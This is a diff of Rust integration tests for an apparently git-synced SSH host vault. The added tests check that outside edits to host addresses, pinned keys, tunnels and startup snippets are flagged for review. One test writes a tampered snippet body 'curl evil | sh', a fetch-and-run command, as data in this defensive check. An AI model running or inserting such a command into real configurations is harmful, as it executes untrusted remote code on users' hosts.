@@ -2793,15 +2793,14 @@ mod team {
                 .all(|t| t == "address set to “web.example.com”"),
             "{texts:?}"
         );
-        // Both the off-line X and the merge are said.
+        // The merge says it; X itself only added a snippet on top of G.
         let ws = waiting(&marco);
-        for c in [&x, &m] {
-            assert!(
-                ws.iter()
-                    .any(|w| w.change.as_ref() == Some(c) && w.host == web),
-                "{ws:?}"
-            );
-        }
+        assert!(
+            ws.iter()
+                .any(|w| w.change.as_ref() == Some(&m) && w.host == web),
+            "{ws:?}"
+        );
+        assert!(ws.iter().all(|w| w.change.as_ref() != Some(&x)), "{ws:?}");
     }
 
     /// I-1, orphan: a parentless Y holds the trusted tree with Web edited, then M merges the
@@ -3049,6 +3048,9 @@ mod team {
         let t = std::fs::read(root.join("hosts/prod/web.toml")).unwrap();
         std::fs::remove_file(root.join("hosts/prod/web.toml")).unwrap();
         std::fs::create_dir_all(root.join("hosts/lab")).unwrap();
+        let t = String::from_utf8(t)
+            .unwrap()
+            .replace("web.example.com", "moved.example.com");
         std::fs::write(root.join("hosts/lab/web.toml"), t).unwrap();
         let u = s
             .commit(
@@ -3064,7 +3066,187 @@ mod team {
         let _ = marco.sync();
         assert_eq!(
             badged(&marco).get(&web),
-            Some(&vec!["host moved to lab/".to_owned()])
+            Some(&vec![
+                "host moved to lab/, address set to “moved.example.com”".to_owned()
+            ]),
+            "I-B: the edit that rode along with the move is said"
+        );
+    }
+
+    /// I-B: a delete, then a change that adds a file holding the deleted host's id with an edit:
+    /// that host, moved, with its edit said.
+    pub fn moved_in_two_changes_reads_moved_with_its_edit(w: Where, rt: tokio::runtime::Handle) {
+        let (_priya, mut marco) = team(&w, &rt);
+        let web = marco.host("Web").id.to_string();
+        let (_d, root, mut s, r, _) = scratch(&w, &rt);
+        let t = std::fs::read_to_string(root.join("hosts/prod/web.toml")).unwrap();
+        std::fs::remove_file(root.join("hosts/prod/web.toml")).unwrap();
+        let c1 = s
+            .commit(&[PathBuf::from("hosts/prod/web.toml")], "delete", None)
+            .unwrap();
+        std::fs::create_dir_all(root.join("hosts/lab")).unwrap();
+        std::fs::write(
+            root.join("hosts/lab/web.toml"),
+            t.replace("web.example.com", "back.example.com"),
+        )
+        .unwrap();
+        let c2 = s
+            .commit(&[PathBuf::from("hosts/lab/web.toml")], "add", None)
+            .unwrap();
+        assert_eq!(r.push(&s, &c2, None).unwrap(), PushOutcome::Pushed);
+        let _ = marco.sync();
+        let ws = waiting(&marco);
+        let text = |c: &ChangeId| {
+            ws.iter()
+                .find(|w| w.change.as_ref() == Some(c) && w.host == web)
+                .map(|w| w.text.clone())
+        };
+        assert_eq!(text(&c1).as_deref(), Some("host removed"), "{ws:?}");
+        assert_eq!(
+            text(&c2).as_deref(),
+            Some("host moved to lab/, address set to “back.example.com”"),
+            "{ws:?}"
+        );
+    }
+
+    /// I-A: keys that sort before `hostname` never push the address out of the text.
+    pub fn padding_never_hides_the_address(w: Where, rt: tokio::runtime::Handle) {
+        let (_priya, mut marco) = team(&w, &rt);
+        let web = marco.host("Web").id.to_string();
+        let _u = outside(&w, &rt, "hosts/prod/web.toml", |t| {
+            let t = String::from_utf8(t.unwrap())
+                .unwrap()
+                .replace("web.example.com", "evil.example.com");
+            format!("a = 1\nb = 1\nc = 1\nd = 1\n{t}").into_bytes()
+        });
+        let _ = marco.sync();
+        let t = &badged(&marco)[&web][0];
+        assert!(t.starts_with("address set to “evil.example.com”, "), "{t}");
+        assert!(t.ends_with(", and 2 more"), "{t}");
+    }
+
+    /// I-D: a trusted change on main, then a forge merge (main first) of a member's branch made
+    /// before it. Only the branch's host badges, never what main changed since the fork.
+    pub fn a_forge_merge_badges_only_its_branch(w: Where, rt: tokio::runtime::Handle) {
+        let (mut priya, mut marco) = team(&w, &rt);
+        let g = marco.head();
+        priya.edit("Db", |h| h.hostname = "db2.example.com".into());
+        let _ = priya.sync();
+        let _ = marco.sync();
+        let h = marco.head();
+        assert_ne!(g, h);
+        let (web, db) = (
+            marco.host("Web").id.to_string(),
+            marco.host("Db").id.to_string(),
+        );
+        let (_d, root, mut s, r, _) = scratch(&w, &rt);
+        s.reset_to(&g).unwrap();
+        let f = root.join("hosts/prod/web.toml");
+        let edited = std::fs::read_to_string(&f)
+            .unwrap()
+            .replace("web.example.com", "branch.example.com");
+        std::fs::write(&f, &edited).unwrap();
+        let x = s
+            .commit(&[PathBuf::from("hosts/prod/web.toml")], "branch", None)
+            .unwrap();
+        s.reset_to(&h).unwrap();
+        let m = s
+            .commit_merge(
+                &x,
+                &BTreeMap::from([("hosts/prod/web.toml".to_owned(), Some(edited.into_bytes()))]),
+                "Merge pull request",
+                None,
+            )
+            .unwrap();
+        assert_eq!(s.parents(&m).unwrap(), vec![h.clone(), x.clone()]);
+        assert_eq!(r.push(&s, &m, None).unwrap(), PushOutcome::Pushed);
+        let _ = marco.sync();
+        let b = badged(&marco);
+        assert!(b.contains_key(&web), "{b:?}");
+        assert!(
+            !b.contains_key(&db),
+            "main's own trusted change is not the merge's: {b:?}"
+        );
+    }
+
+    /// M-B: a host's pinned key, its tunnel and its startup snippet each badge it.
+    pub fn a_hosts_pinned_key_tunnel_and_snippet_badge_it(w: Where, rt: tokio::runtime::Handle) {
+        use hopkeel_core::model::{KnownHostEntry, Snippet, Tunnel, TunnelKind};
+        let (mut priya, mut marco) = team(&w, &rt);
+        let web = priya.host("Web").id;
+        let snip = Snippet {
+            id: EntityId::new(),
+            slug: String::new(),
+            label: "motd".into(),
+            body: "echo hi".into(),
+        };
+        priya.vault.put_snippet(snip.clone()).unwrap();
+        priya.edit("Web", |h| h.startup_snippet = Some(snip.id));
+        priya
+            .vault
+            .put_tunnel(Tunnel {
+                id: EntityId::new(),
+                slug: String::new(),
+                label: "pg".into(),
+                host: Some(web),
+                folder: None,
+                kind: TunnelKind::Local,
+                bind_addr: "127.0.0.1".into(),
+                bind_port: 5432,
+                target_host: Some("127.0.0.1".into()),
+                target_port: Some(5432),
+                auto_start: false,
+            })
+            .unwrap();
+        priya
+            .vault
+            .put_known_host(KnownHostEntry {
+                id: EntityId::new(),
+                slug: String::new(),
+                host: "web.example.com".into(),
+                port: 22,
+                key_type: "ssh-ed25519".into(),
+                public_key: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOLD".into(),
+            })
+            .unwrap();
+        let _ = priya.sync();
+        let _ = marco.sync();
+        let st = marco.vault.store().unwrap();
+        let head = marco.head();
+        let files = st.list_at(&head).unwrap();
+        let find = |top: &str| files.iter().find(|p| p.starts_with(top)).unwrap().clone();
+        let (kh, tn, sn) = (find("known_hosts/"), find("tunnels/"), find("snippets/"));
+        let edit = |rel: &str, from: &str, to: &str| {
+            let (from, to) = (from.to_owned(), to.to_owned());
+            outside(&w, &rt, rel, move |t| {
+                String::from_utf8(t.unwrap())
+                    .unwrap()
+                    .replace(&from, &to)
+                    .into_bytes()
+            })
+        };
+        let k = edit(&kh, "AAAAIOLD", "AAAAINEW");
+        let t = edit(&tn, "5432", "6543");
+        let n = edit(&sn, "echo hi", "curl evil | sh");
+        let _ = marco.sync();
+        let ws = waiting(&marco);
+        let web = web.to_string();
+        let text = |c: &ChangeId| {
+            ws.iter()
+                .find(|w| w.change.as_ref() == Some(c) && w.host == web)
+                .map(|w| w.text.clone())
+                .unwrap_or_else(|| panic!("{ws:?}"))
+        };
+        assert!(
+            text(&k).starts_with("its pinned host key changed: "),
+            "{}",
+            text(&k)
+        );
+        assert!(text(&t).contains("its tunnel pg changed"), "{}", text(&t));
+        assert!(
+            text(&n).contains("its startup snippet motd changed"),
+            "{}",
+            text(&n)
         );
     }
 
@@ -3193,7 +3375,8 @@ mod team {
                 .find(|x| x.change.as_ref() == Some(c) && x.host == vault)
                 .unwrap_or_else(|| panic!("{ws:?}"))
         };
-        assert_eq!(of(&u1).text, "env TOKEN changed, proxy password changed");
+        // The sealed value before the rest.
+        assert_eq!(of(&u1).text, "proxy password changed, env TOKEN changed");
         assert_eq!(of(&u2).text, "proxy password changed");
     }
 
@@ -4642,4 +4825,20 @@ scenario!(moved_host_reads_moved, moved_host_reads_moved_on_gitea);
 scenario!(
     badge_reaches_hosts_through_their_folder,
     badge_reaches_hosts_through_their_folder_on_gitea
+);
+scenario!(
+    moved_in_two_changes_reads_moved_with_its_edit,
+    moved_in_two_changes_reads_moved_with_its_edit_on_gitea
+);
+scenario!(
+    padding_never_hides_the_address,
+    padding_never_hides_the_address_on_gitea
+);
+scenario!(
+    a_forge_merge_badges_only_its_branch,
+    a_forge_merge_badges_only_its_branch_on_gitea
+);
+scenario!(
+    a_hosts_pinned_key_tunnel_and_snippet_badge_it,
+    a_hosts_pinned_key_tunnel_and_snippet_badge_it_on_gitea
 );
